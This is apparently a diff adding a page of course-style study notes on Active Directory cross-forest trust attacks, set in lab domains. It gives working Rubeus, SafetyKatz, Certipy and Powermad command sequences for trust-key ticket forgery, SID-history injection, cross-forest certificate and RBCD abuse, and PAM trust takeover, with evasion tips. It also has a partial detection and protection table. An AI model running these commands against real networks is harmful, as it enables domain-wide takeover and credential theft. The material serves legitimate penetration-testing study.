+<p>If you have an <strong>Unconstrained Delegation</strong> server in the child, you can force <strong>the root DC</strong> to authenticate to it (Printer Bug) and take its TGT → DCSync on the root. Details are in the <strong>AD-Kerberos-Delegation</strong> note.</p>
+<h2 id="AD-Trusts-Cross-Forest-s17"><span class="num">3.</span> External Trusts and Forest Trusts: SID Filtering <a class="anchor" href="#AD-Trusts-Cross-Forest-s17" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Trusts-Cross-Forest-s18">3.1 The Trust Key across an External Trust <a class="anchor" href="#AD-Trusts-Cross-Forest-s18" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;        <span class="c"> # <bdi dir="ltr">on the DC that holds the external trust</bdi></span>
+Rubeus.exe silver /service:krbtgt/&lt;CURRENT or TARGET realm&gt; /rc4:&lt;trust key&gt; /sid:&lt;current domain SID&gt; /ldap /user:Administrator /nowrap
+Rubeus.exe asktgs /service:cifs/eurocorp-dc.eurocorp.LOCAL /dc:eurocorp-dc.eurocorp.LOCAL /ptt /ticket:&lt;FORGED TICKET&gt;
+dir \\eurocorp-dc.eurocorp.local\SharedwithDCorp\</code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s19">3.2 SID Filtering and its gap (RID &gt; 1000) <a class="anchor" href="#AD-Trusts-Cross-Forest-s19" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The idea:</strong> <strong>SID Filtering</strong> removes <strong>high-privilege</strong> SIDs from the SID History of any TGT crossing <strong>the forest boundary</strong> → you cannot become Enterprise Admin in the other forest with the trick above.</p>
+<p class="k k-warn"><strong>The gap (from the MS-PAC table):</strong> SIDs of the form <code>S-1-5-21-&lt;Domain&gt;-R</code> with <strong>R ≥ 1000</strong> (manually created users and groups) are <strong>not filtered</strong> on domain and <strong>external</strong> trust boundaries. So if the trust is <strong>external</strong>, or a <strong>forest trust with SID History enabled</strong> (<code>/enablesidhistory:yes</code>, shown as <strong><code>SIDFilteringForestAware = True</code></strong>), you can inject the SID of a <strong>group with RID &gt; 1000</strong> in the other forest and take its privileges.</p>
+<figure><img src="../images/diag-trust-sid-filtering.png" alt="SID Filtering – what passes" width="1500" height="703" loading="lazy" decoding="async"><figcaption>Whether the ExtraSids in the ticket pass depends on the trust type: <strong>inside the forest</strong> there is no filtering (unless Quarantined) → <strong>a default Forest trust</strong> is strict → <strong>Forest trust + SID History</strong> (<code>SIDFilteringForestAware</code>) lets groups with <strong>RID ≥ 1000</strong> through → <strong>a PAM trust</strong> lets even EA through → <strong>External</strong> removes the high SIDs.</figcaption></figure>
+<div class="table" tabindex="0"><table><thead><tr>
+<th><code>IntraForest</code></th>
+<th><code>SIDFilteringForestAware</code></th>
+<th><code>SIDFilteringQuarantined</code></th>
+<th>What it means</th>
+<th>Attack</th>
+</tr>
+</thead><tbody><tr>
+<td>True</td>
+<td>—</td>
+<td>False</td>
+<td>Inside the forest, no filtering</td>
+<td><code>/sids:&lt;root&gt;-519</code> → <strong>EA</strong> (section 2)</td>
+</tr>
+<tr>
+<td>True</td>
+<td>—</td>
+<td>True</td>
+<td>Manual quarantine (rare)</td>
+<td>Foreign SIDs are removed</td>
+</tr>
+<tr>
+<td>False</td>
+<td>False</td>
+<td>False</td>
+<td>A default forest trust</td>
+<td>Access as yourself only + ACLs / FSPs</td>
+</tr>
+<tr>
+<td>False</td>
+<td>True</td>
+<td>False</td>
+<td>forest trust + <code>/enablesidhistory:yes</code></td>
+<td>A group with <strong>RID ≥ 1000</strong> in <code>/sids</code> (EUAdmins 1106)</td>
+</tr>
+<tr>
+<td>False</td>
+<td>True + <code>PIM_TRUST</code></td>
+<td>False</td>
+<td>PAM trust</td>
+<td>Shadow Principal → <strong>EA</strong> in production (section 6)</td>
+</tr>
+<tr>
+<td>False</td>
+<td>False</td>
+<td>True</td>
+<td>external trust (quarantine)</td>
+<td>Access as yourself only</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADTrust -Filter *                                    <span class="c"> # <bdi dir="ltr">SIDFilteringForestAware = True → SID History enabled</bdi></span>
+Get-ADGroup -Filter 'SID -ge &quot;S-1-5-21-&lt;target domain&gt;-1000&quot;' -Server euvendor.local  <span class="c"> # <bdi dir="ltr">groups with RID &gt;= 1000</bdi></span>
+
+Rubeus.exe silver /user:Administrator /ldap /service:krbtgt/eu.local /aes256:&lt;trust key&gt; /sids:&lt;euvendor SID&gt;-1106 /nowrap  <span class="c"> # <bdi dir="ltr">1106 = EUAdmins</bdi></span>
+Rubeus.exe asktgs /service:host/euvendor-net.euvendor.local /dc:euvendor-dc.euvendor.local /ptt /ticket:&lt;ticket&gt;
+winrs -r:euvendor-net.euvendor.local cmd</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> A forged referral TGT looks normal to the other DC. MDI may detect an unusual SID History.</p>
+<h3 id="AD-Trusts-Cross-Forest-s20">3.3 AD CS across the forest <a class="anchor" href="#AD-Trusts-Cross-Forest-s20" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a></p>
+<p class="k k-note"><strong>The idea:</strong> AD CS can be configured for <strong>cross-forest enrollment</strong>: one forest holds the PKI (the resource forest) and the other forests (account forests) trust its CA. It is used in company mergers, a central PKI for several forests, or access for vendors and partners. Setup steps:</p>
+<ul>
+<li>A resource forest + a <strong>bidirectional trust</strong> with the account forests.</li>
+<li>Enable <strong>LDAP referral</strong> on the enterprise CAs.</li>
+<li>Add the CA&#39;s machine account to the <strong>Cert Publishers</strong> group in each account forest.</li>
+<li>Publish the root CA certificate in the account forests.</li>
+<li>Synchronize the templates and other PKI objects with <strong>PKISync</strong>.</li>
+</ul>
+<p class="k k-target"><strong>Abuse:</strong> if your forest&#39;s CA is <strong>trusted</strong> in another forest, and there is a weak template (ESC1 = <strong>EnrolleeSuppliesSubject</strong>) you can enroll in → you request a certificate with the UPN of <strong>the other forest&#39;s admin</strong> → PKINIT there → <strong>EA in the other forest</strong>.</p>
+<figure><img src="../images/diag-crossforest-adcs.png" alt="Cross-Forest AD CS" width="1500" height="696" loading="lazy" decoding="async"><figcaption>(1) Our CA (<code>TECHCORP-DC-CA</code>) is published in <code>usvendor</code>&#39;s <code>Enrollment Services</code> → (2) the SID of the Administrator there → (3-4) a certificate from a weak template with UPN <code>administrator@usvendor.local</code> → (5-6) PKINIT on <code>usvendor-dc</code> → TGT + NT hash.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) the CAs that usvendor.local trusts</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=usvendor,DC=local&quot; -Filter * -Server usvendor.local</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">2) the Administrator's SID in the other forest (with the pawadmin ticket – ccache)</bdi></span>
+export KRB5CCNAME=/mnt/c/AD/Tools/pawadmin@US.TECHCORP.LOCAL.ccache
+certipy account -k -u pawadmin@us.techcorp.local -user administrator -target usvendor-dc.usvendor.local read
+<span class="c"># <bdi dir="ltr">3) a certificate with the usvendor admin's UPN from a weak template on our CA (+ the SID for strong mapping)</bdi></span>
+certipy req -k -u pawadmin@us.techcorp.local -ca TECHCORP-DC-CA -target techcorp-dc.techcorp.local -template &lt;WEAK_TEMPLATE&gt; -upn administrator@usvendor.local -sid &lt;usvendor Administrator SID&gt;
+<span class="c"># <bdi dir="ltr">4) PKINIT on the other forest's DC → TGT + NT hash</bdi></span>
+certipy auth -pfx administrator.pfx -dc-ip &lt;usvendor-dc IP&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li><code>pawadmin</code> has <strong>enrollment rights</strong> on the template, and the template has <strong>EnrolleeSuppliesSubject</strong> → you can write any UPN (ESC1).</li>
+<li><code>-sid</code> puts the SID into the certificate for <strong>strong certificate mapping</strong> (KB5014754) on updated DCs.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> The certificate request is logged on the CA (Event 4886/4887) with a UPN different from the requester, which is obvious to anyone reviewing the issued certificates. PKINIT = 4768 with pre-auth type 16.</p>
+<h2 id="AD-Trusts-Cross-Forest-s21"><span class="num">4.</span> Cross-Forest RBCD <a class="anchor" href="#AD-Trusts-Cross-Forest-s21" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Kevin-Robertson/Powermad"><svg aria-hidden="true"><use href="#i-git"/></svg>Kevin-Robertson/Powermad</a>
+<a class="tool" dir="ltr" href="https://github.com/MichaelGrafnetter/DSInternals"><svg aria-hidden="true"><use href="#i-git"/></svg>MichaelGrafnetter/DSInternals</a></p>
+<p class="k k-note"><strong>The idea:</strong> RBCD works across a forest trust. And the best part: <strong>the trust account</strong> (<code>EU$</code>, for example) is treated in the other forest as a <strong>Domain User</strong> → it can add up to <strong>10 machines</strong> (MachineAccountQuota).</p>
+<figure><img src="../images/diag-cross-forest-rbcd.png" alt="Cross-Forest RBCD" width="1500" height="695" loading="lazy" decoding="async"><figcaption>(1) ACEs in <code>eu.local</code> for your SID → <code>fileadmin</code> has Write on <code>eu-file</code> → (2) DCSync the trust account <code>eu$</code> → (3) a TGT with it (Domain User in <code>eu.local</code>) → a new machine through the MAQ → (4) RBCD on <code>eu-file</code> → (5-7) S4U against <code>eu-dc</code> → administrator on <code>eu-file</code>.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) look for your ACLs in the other forest by SID (the name will not resolve across the trust)</bdi></span>
+Get-DomainObjectAcl -Domain eu.local -ResolveGUIDs | ?{$_.SecurityIdentifier -match '&lt;your user SID&gt;'}
+
+<span class="c"># <bdi dir="ltr">2) the trust account's keys (DCSync from your own domain)</bdi></span>
+Get-ADReplAccount -SamAccountName eu$ -Server us-dc
+
+<span class="c"># <bdi dir="ltr">3) with it, create a new machine in eu.local (Powermad – follow their machine naming style)</bdi></span>
+Rubeus.exe asktgt /user:eu$ /aes256:&lt;eu$ AES256&gt; /domain:eu.local /opsec /ptt       <span class="c"> # <bdi dir="ltr">a TGT for the trust account = Domain User in eu.local</bdi></span>
+. C:\AD\Tools\Powermad\Powermad.ps1
+New-MachineAccount -Domain eu.local -MachineAccount eu-wkstnX -Password $(ConvertTo-SecureString '&lt;machine password&gt;' -AsPlainText -Force) -Verbose
+
+<span class="c"># <bdi dir="ltr">4) configure RBCD on the target for the new machine (from a session with the ticket of fileadmin, who has Write on eu-file)</bdi></span>
+Set-ADComputer -Identity eu-file -Server eu.local -PrincipalsAllowedToDelegateToAccount 'eu-wkstnX$'
+
+<span class="c"># <bdi dir="ltr">5) the new machine's key → a TGT for it</bdi></span>
+Rubeus.exe hash /user:eu-wkstnX$ /password:&lt;machine password&gt; /domain:eu.local
+Rubeus.exe asktgt /user:eu-wkstnX$ /aes256:&lt;eu-wkstnX$ AES256&gt; /domain:eu.local /opsec /force /outfile:C:\AD\Tools\eu-wkstnX.kirbi
+
+<span class="c"># <bdi dir="ltr">6) S4U across the forest → log on</bdi></span>
+Rubeus.exe s4u /user:eu-wkstnX$ /domain:eu.local /msdsspn:cifs/eu-file.eu.local /impersonateuser:administrator /altservice:http,host,cifs /dc:eu-dc.eu.local /ptt /ticket:C:\AD\Tools\eu-wkstnX.kirbi
+klist
+winrs -r:eu-file.eu.local cmd</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li><code>asktgt /user:eu$</code>: the trust account&#39;s AES key came from <code>Get-ADReplAccount</code> (step 2) → a ticket as a Domain User in eu.local.</li>
+<li><code>Rubeus hash</code>: converts the machine password you chose to AES256 so the <code>asktgt</code> uses AES (quieter than RC4).</li>
+<li><code>/altservice:http,host,cifs</code>: from the same ticket you get CIFS (files), HTTP (WinRM) and HOST.</li>
+<li class="k k-tip"><strong>A naming example:</strong> a trust between <code>Test.local ⇄ Corp.local</code> → in <code>Test.local</code> you find the account <strong><code>CORP$</code></strong>, and in <code>Corp.local</code> the account <strong><code>TEST$</code></strong>. That <code>TEST$</code> account inside Corp.local = an ordinary user that can add 10 machines.</li>
+</ul>
+<p class="k k-note"><strong>Why a new machine instead of ours?</strong> The course says Rubeus <strong>fails at s4u across forests</strong> if you use a machine from your own forest → the machine must be <strong>in the target forest</strong>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Creating a computer account (Powermad) is <strong>not OPSEC safe</strong> (Event 4741), as the course itself says.</p>
+<h2 id="AD-Trusts-Cross-Forest-s22"><span class="num">5.</span> Foreign Security Principals (FSPs) and ACLs across the forest <a class="anchor" href="#AD-Trusts-Cross-Forest-s22" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong></p>
+<ul>
+<li>An <strong>FSP</strong> = represents a principal from <strong>another forest</strong> (or special identities such as Authenticated Users). <strong>Only the SID</strong> is stored, in the <strong>ForeignSecurityPrincipals</strong> container, and it is resolved through the trust.</li>
+<li>FSPs let you add outside principals to <strong>Domain Local groups</strong> → so they can reach resources.</li>
+<li>They are often forgotten, misconfigured or hard to clean up → <strong>an opportunity</strong>.</li>
+<li><strong>ACLs:</strong> a principal from another forest may be granted rights <strong>directly in an ACL</strong> → this does <strong>not appear</strong> in the FSP container (which is only filled when the principal is added to a group).</li>
+</ul>
+<h3 id="AD-Trusts-Cross-Forest-s23">5.0 Background you need: group types and scopes <a class="anchor" href="#AD-Trusts-Cross-Forest-s23" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>A group</strong> is an object that collects users, computers and other groups so you can give them permissions, delegate administrative tasks or build email lists. There are <strong>two types</strong>:</p>
+<ul>
+<li><strong>Security group:</strong> grants permissions (a security principal that can appear in a DACL). This is the one that matters in attacks.</li>
+<li><strong>Distribution group:</strong> email lists (Exchange / Outlook) only; it <strong>cannot</strong> grant permissions.</li>
+</ul>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Scope</th>
+<th>Where members come from</th>
+<th>Where its permissions apply</th>
+<th>The idea</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Global</strong></td>
+<td>Its own domain <strong>only</strong></td>
+<td>Any domain in the forest or trusted</td>
+<td><strong>&quot;Who&quot;</strong> the user is (department / role): <code>Finance_Users</code></td>
+</tr>
+<tr>
+<td><strong>Domain Local</strong></td>
+<td><strong>Any domain</strong> + <strong>trusted forests</strong> (as FSPs)</td>
+<td>Its own domain only</td>
+<td><strong>&quot;What it can reach&quot;</strong> (resource): <code>FileServer_Finance_Read</code></td>
+</tr>
+<tr>
+<td><strong>Universal</strong></td>
+<td>Any domain in <strong>the same forest</strong></td>
+<td>Any domain in the forest</td>
+<td>Collects Global groups from different domains (stored in the GC)</td>
+</tr>
+</tbody></table></div>
+<figure><img src="../images/diag-agdlp.png" alt="AGDLP / AGUDLP" width="1500" height="335" loading="lazy" decoding="async"><figcaption>The <strong>AGDLP</strong> model: <strong>A</strong>ccount → <strong>G</strong>lobal (who) → <strong>D</strong>omain <strong>L</strong>ocal (what it can reach) → <strong>P</strong>ermission. With more than one domain, <strong>AGUDLP</strong>: a Global from each domain → <strong>U</strong>niversal → Domain Local. 🎯 For the attacker: a principal from <strong>another forest</strong> can only be placed in a <strong>Domain Local</strong> group (including Builtin ones such as <code>Administrators</code>) → look there.</figcaption></figure>
+<figure><img src="../images/group-scope-conversion.png" alt="Converting the scope" width="1266" height="839" loading="lazy" decoding="async"><figcaption>Converting the scope: <strong>Global → Universal</strong> if it is not a member of another Global, <strong>Universal → Global</strong> if it has no Universal members, <strong>Domain Local → Universal</strong> if it has no Domain Local members, <strong>Universal → Domain Local</strong> is always allowed, and <strong>Global ↔ Domain Local</strong> directly is not allowed (go through Universal).</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADGroup -Filter * -Properties GroupScope,GroupCategory | select Name,GroupScope,GroupCategory         <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+Get-DomainGroup -Properties samaccountname,grouptype                                                      <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
+Get-ADGroup -Filter {GroupScope -eq &quot;DomainLocal&quot;} | select Name                                       <span class="c"> # <bdi dir="ltr">where FSPs may be</bdi></span></code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s24">5.1 FSPs and external ACLs <a class="anchor" href="#AD-Trusts-Cross-Forest-s24" aria-label="Link to this section">#</a></h3>
+<figure><img src="../images/diag-fsp.png" alt="Foreign Security Principals" width="1500" height="500" loading="lazy" decoding="async"><figcaption>A principal from another forest gets access in two ways: <strong>membership in a Domain Local group</strong> (an FSP object is created for it in <code>CN=ForeignSecurityPrincipals</code>) or <strong>an ACE directly in an ACL</strong> (no FSP object → you have to search by SID).</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">FSPs</bdi></span>
+Find-ForeignGroup -Verbose                     <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
+Find-ForeignUser -Verbose
+Get-ADObject -Filter {objectClass -eq &quot;foreignSecurityPrincipal&quot;}    <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+
+<span class="c"># <bdi dir="ltr">ACLs for outside principals</bdi></span>
+Find-InterestingDomainAcl -Domain dbvendor.local</code></pre></div>
+<h4 id="AD-Trusts-Cross-Forest-s25">Enumerating FSPs in detail <a class="anchor" href="#AD-Trusts-Cross-Forest-s25" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) the trust and its direction (from db.local)</bdi></span>
+Get-ADTrust -Filter * | select Source,Target,TGTDelegation,TrustAttributes,Direction,DisallowTransivity,ForestTransitive,IntraForest,SelectiveAuthentication,SIDFilteringForestAware,SIDFilteringQuarantined
+<span class="c"># <bdi dir="ltr">2) the other domain's SID (to recognize its FSPs)</bdi></span>
+Get-ADDomain -Server dbvendor.local | select DomainSID
+<span class="c"># <bdi dir="ltr">3) every FSP in db.local</bdi></span>
+Get-ADObject -Filter {objectClass -eq &quot;foreignSecurityPrincipal&quot;} | select -Expand DistinguishedName
+<span class="c"># <bdi dir="ltr">4) who owns this SID in dbvendor?</bdi></span>
+Get-ADUser -Server dbvendor.local -Identity S-1-5-21-&lt;dbvendor&gt;-5104
+<span class="c"># <bdi dir="ltr">5) which of our groups is this FSP a member of?</bdi></span>
+$fsp = 'CN=S-1-5-21-&lt;dbvendor&gt;-5104,CN=ForeignSecurityPrincipals,DC=db,DC=local'
+Get-ADGroup -LDAPFilter &quot;(member=$fsp)&quot; | select Name,DistinguishedName,GroupScope,GroupCategory
+<span class="c"># <bdi dir="ltr">PowerView: every group with outside members</bdi></span>
+Find-ForeignGroup -Verbose</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> FSPs should be reviewed and removed when not needed, because they may be highly privileged without anyone noticing (accounts from another forest with rights in yours).</p>
+<h2 id="AD-Trusts-Cross-Forest-s26"><span class="num">6.</span> PAM Trust (Bastion / Red Forest) <a class="anchor" href="#AD-Trusts-Cross-Forest-s26" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> a <strong>PAM trust</strong> is created between a <strong>Bastion forest</strong> (Red Forest) and the <strong>Production forest</strong> it manages. It allows managing production <strong>with high privileges but without production credentials</strong>, through <strong>Shadow Principals</strong> in the bastion that are <strong>tied to the SIDs of the DA / EA groups in production</strong>. If you compromise the bastion or a member of a Shadow Principal → <strong>all of production</strong>.</p>
+<figure><img src="../images/diag-pam-trust.png" alt="PAM Trust – Shadow Principals" width="1500" height="627" loading="lazy" decoding="async"><figcaption>(1) A trust with <code>ForestTransitive</code> and without <code>SIDFilteringQuarantined</code> = PAM → (2) <code>msDS-ShadowPrincipalSid</code> = the SID of Enterprise Admins in production → (3) a member of the shadow principal → (4-5) <code>Enter-PSSession</code> on <code>production-dc</code> = <strong>EA in production</strong>.</figcaption></figure>
+<p class="k k-note"><strong>The full picture (Microsoft + labofapenetrationtester):</strong></p>
+<ul>
+<li>You have ordinary <strong>Production / User forests</strong>, and an isolated <strong>Bastion (Red / Administration) forest</strong> holding the admins and sensitive assets. <strong>PAM</strong> was introduced in <strong>Server 2016</strong> to reduce credential theft (PtH and phishing).</li>
+<li>You want to manage production <strong>without</strong>: modifying the Administrators group there, changing ACLs there, or having admins perform an <strong>interactive logon</strong> on production machines (so their credentials are never exposed).</li>
+<li>The solution: <strong>Shadow Security Principals</strong>: objects of class <code>msDS-ShadowPrincipal</code> in <code>CN=Shadow Principal Configuration,CN=Services,CN=Configuration</code> in the <strong>bastion</strong>, each containing:</li>
+</ul>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Attribute</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><code>Name</code></td>
+<td>The Shadow Principal&#39;s name</td>
+</tr>
+<tr>
+<td><code>member</code></td>
+<td>The <strong>bastion</strong> users tied to it</td>
+</tr>
+<tr>
+<td><code>msDS-ShadowPrincipalSid</code></td>
+<td>The SID it represents in <strong>production</strong> (for example Enterprise Admins <code>-519</code>)</td>
+</tr>
+</tbody></table></div>
+<ul>
+<li><strong>Temporary Group Membership:</strong> a membership with a <strong>TTL</strong>; when it expires, the user&#39;s TGT stops working.</li>
+<li>The PAM trust is <strong>one-way</strong> (production trusts the bastion), and it has <strong><code>/EnableSIDHistory:yes</code></strong> (allows injecting production SIDs into bastion tickets) and <strong><code>/EnablePIMTrust:yes</code></strong> (allows even high SIDs such as EA → it goes past the automatic SID filtering). From the bastion&#39;s side you see <code>ForestTransitive = True</code> and <code>SIDFilteringQuarantined = False</code>.</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">from techcorp-dc: the trusts + do I have access to the bastion?</bdi></span>
+Get-ADTrust -Filter *
+Get-ADObject -Filter {objectClass -eq &quot;foreignSecurityPrincipal&quot;} -Server bastion.local
+
+<span class="c"># <bdi dir="ltr">on bastion-dc: is there a PAM trust? (ForestTransitive + not Quarantined)</bdi></span>
+$bastiondc = New-PSSession bastion-dc.bastion.local
+Invoke-Command -ScriptBlock {Get-ADTrust -Filter {(ForestTransitive -eq $True) -and (SIDFilteringQuarantined -eq $False)}} -Session $bastiondc
+
+<span class="c"># <bdi dir="ltr">who are the members of the Shadow Principals?</bdi></span>
+Invoke-Command -ScriptBlock {Get-ADObject -SearchBase (&quot;CN=Shadow Principal Configuration,CN=Services,&quot; + (Get-ADRootDSE).configurationNamingContext) -Filter * -Properties * | select Name,member,msDS-ShadowPrincipalSid | fl} -Session $bastiondc
+
+<span class="c"># <bdi dir="ltr">as a member of the Shadow Principal: log on to production directly</bdi></span>
+Enter-PSSession 192.168.102.1 -Authentication NegotiateWithImplicitCredential</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">as a member of the Shadow Principal (the bastion's Administrator): a TGT in a new process</bdi></span>
+Rubeus.exe asktgt /domain:bastion.local /user:administrator /aes256:&lt;AES256&gt; /dc:bastion-dc.bastion.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+ls \\production-dc.production.local\C$
+<span class="c"># <bdi dir="ltr">the lab method (if the trust does not support AES): TrustedHosts → then Enter-PSSession with the IP and NegotiateWithImplicitCredential (above)</bdi></span>
+Set-Item WSMan:\localhost\Client\TrustedHosts * -Force</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li>PowerShell Remoting and WMI work with <strong>implicit credentials</strong>. <strong>RDP</strong> needs explicit credentials.</li>
+<li><strong>Persistence (labofapenetrationtester):</strong> add a user to the Shadow Principal&#39;s <code>member</code>, or give a user just <strong>Read Members + Write Members</strong> on the object (quieter).</li>
+<li><strong>Detection:</strong> the bastion has <strong>no default logging</strong> for changes to Shadow Principal membership or their ACLs. In production you only see 4624, 4672 and 4634, and they look like ordinary administration.</li>
+</ul>
+<h2 id="AD-Trusts-Cross-Forest-s27"><span class="num">7.</span> Trusting → Trusted with the trust account (the reverse direction) <a class="anchor" href="#AD-Trusts-Cross-Forest-s27" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> the trust account of the <strong>trusting</strong> domain (for example <code>PRODUCTION$</code>) is <strong>a member of Domain Users</strong> in the <strong>trusted</strong> domain, and this is the <strong>default configuration</strong>. So with the trust key you can get <strong>a TGT as a Domain User</strong> in the other forest, <strong>against the normal access direction</strong>.</p>
+<p><strong>A Domain User in the other forest can:</strong> enumerate, create DNS records, add machines to the domain, abuse weak certificate templates, Kerberoast / AS-REP Roast...</p>
+<figure><img src="../images/diag-trust-account.png" alt="Trusting → Trusted with the trust account" width="1500" height="530" loading="lazy" decoding="async"><figcaption>(1) <code>lsadump::trust /patch</code> on the trusting DC → the [Out] key → (2-3) a TGT as <code>PRODUCTION$</code> in <code>bastion.local</code> (a member of Domain Users) → (4) everything a domain user can do: enumeration, SYSVOL, DNS, Kerberoast and templates.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;      <span class="c"> # <bdi dir="ltr">on production-dc: the [Out] key for bastion</bdi></span>
+Rubeus.exe asktgt /user:PRODUCTION$ /domain:BASTION.LOCAL /aes256:&lt;aes256 key&gt; /dc:Bastion-DC.BASTION.LOCAL /ptt
+ls \\bastion-dc.bastion.local\SYSVOL</code></pre></div>
+<h2 id="AD-Trusts-Cross-Forest-s28"><span class="num">8.</span> Abusing Trust Transitivity <a class="anchor" href="#AD-Trusts-Cross-Forest-s28" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> a <strong>bidirectional non-transitive external trust</strong> should not let <code>eu.local</code> reach <code>techcorp.local</code> (the root). But referral TGTs are encrypted with trust keys that exist on the DCs of both sides → you can &quot;<strong>land</strong>&quot; in <code>us.techcorp.local</code> as a service (service realm) and get <strong>a local TGT</strong> there, then use it for the second trust (child ↔ root – transitive).</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) a TGT for eu\administrator</bdi></span>
+Rubeus.exe asktgt /user:Administrator /domain:eu.local /aes256:&lt;AES&gt; /nowrap
+<span class="c"># <bdi dir="ltr">2) a referral TGT for us.techcorp.local (the external trust)</bdi></span>
+Rubeus.exe asktgs /service:krbtgt/us.techcorp.local /dc:eu-dc.eu.local /nowrap /ticket:&lt;TGT&gt;
+<span class="c"># <bdi dir="ltr">3) a &quot;local&quot; TGT in us.techcorp.local (service realm = us.techcorp.local)</bdi></span>
+Rubeus.exe asktgs /service:krbtgt/us.techcorp.local /dc:us-dc.us.techcorp.local /targetdomain:us.techcorp.local /nowrap /ticket:&lt;referral TGT&gt;
+<span class="c"># <bdi dir="ltr">4) a referral TGT for techcorp.local (child → root)</bdi></span>
+Rubeus.exe asktgs /service:krbtgt/techcorp.local /dc:us-dc.us.techcorp.local /targetdomain:us.techcorp.local /nowrap /ticket:&lt;local TGT&gt;
+<span class="c"># <bdi dir="ltr">5) a TGS for any service in the root</bdi></span>
+Rubeus.exe asktgs /service:cifs/techcorp-dc.techcorp.local /dc:techcorp-dc.techcorp.local /nowrap /ptt /ticket:&lt;referral TGT&gt;</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> These are all <strong>real</strong> Kerberos requests (nothing is forged), so they are hard to detect.</p>
+<h2 id="AD-Trusts-Cross-Forest-s29">Detection and protection <a class="anchor" href="#AD-Trusts-Cross-Forest-s29" aria-label="Link to this section">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Attack</th>
+<th>Detection</th>
+<th>Protection</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>SID History (child → root)</strong></td>
+<td>MDI &quot;Suspicious SID History&quot;, 4769 with unusual ExtraSids</td>
+<td>Treat <strong>every DC in the forest as Tier 0</strong>; the forest is the boundary</td>
+</tr>
+<tr>
+<td><strong>Trust key abuse</strong></td>
+<td>TDO extraction / <code>lsadump::trust</code>, unusual referral TGTs</td>
+<td>Rotate trust keys, monitor DCSync on trust <code>$</code> accounts</td>
+</tr>
+<tr>
+<td><strong>External / Forest trusts</strong></td>
+<td>SIDs from another forest in PACs</td>
+<td>Leave <strong>SID Filtering</strong> on (do not enable <code>/enablesidhistory</code>), <strong>Selective Authentication</strong></td>
+</tr>
+<tr>
+<td><strong>Cross-forest RBCD</strong></td>
+<td>4741 (a new machine by a trust account), 5136</td>
+<td><code>MachineAccountQuota = 0</code>, review ACLs containing external SIDs</td>
+</tr>
+<tr>
+<td><strong>FSPs / ACLs</strong></td>
+<td>— (enumeration)</td>
+<td>Clean up FSPs and external ACLs regularly</td>
+</tr>
+<tr>
